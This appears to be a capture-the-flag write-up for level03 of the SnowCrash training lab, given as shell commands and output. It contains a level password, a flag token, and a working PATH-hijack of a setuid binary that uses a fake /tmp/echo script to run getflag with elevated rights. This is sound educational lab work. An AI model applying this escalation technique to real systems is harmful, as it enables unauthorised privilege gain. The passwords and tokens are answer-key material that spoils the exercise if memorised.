@@ -1,0 +1,64 @@
+#log with SSH on localhost or IP shown on network
+ssh level03@127.0.0.1 -p 4242
+
+# LOGIN
+Login: level03
+password : kooda2puivaav1idi4f57q8iq
+
+#Find password then login on flagXX and getflag
+su flag03
+getflag
+
+#get the token given for next lvl password
+
+***********************************
+
+level03@SnowCrash:~$ users
+level00 level01 level02
+level03@SnowCrash:~$ groups
+level03 users
+
+level03@SnowCrash:~$ ls -lR
+.:
+total 12
+-rwsr-sr-x 1 flag03 level03 8627 Mar  5  2016 level03
+
+#We have 's' rights on :
+U : will execute on proprietary privileges
+G : will execute on proprietary group
+
+level03@SnowCrash:~$ ./level03
+Exploit me
+
+#we can search this line :
+strace to see all system calls
+strings to see all strings in executable
+
+#we can see in strings :
+/usr/bin/env echo Exploit me
+
+We can exploit PATH to redirect exec to an other binary
+
+#Create a script echo in /tmp to exec getflag when echo is called
+level03@SnowCrash:~$ echo '/bin/getflag' > /tmp/echo
+
+#Adding exec rights
+level03@SnowCrash:~$ chmod +x /tmp/echo
+level03@SnowCrash:~$ ls -la /tmp/echo
+-rwxrwxr-x 1 level03 level03 13 Jun  2 00:35 /tmp/echo
+
+# add /tmp to the env PATH
+level03@SnowCrash:~$ env | grep PATH
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games
+level03@SnowCrash:~$ export PATH=/tmp:$PATH
+
+#We have this now
+level03@SnowCrash:~$ env | grep PATH
+PATH=/tmp:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games
+
+#exec bin to send it's echo replaced by getflag
+level03@SnowCrash:~$ ./level03
+Check flag.Here is your token : qi0maab88jeaj46qoumi7maus
+
+# switch level to 04 :
+su level04
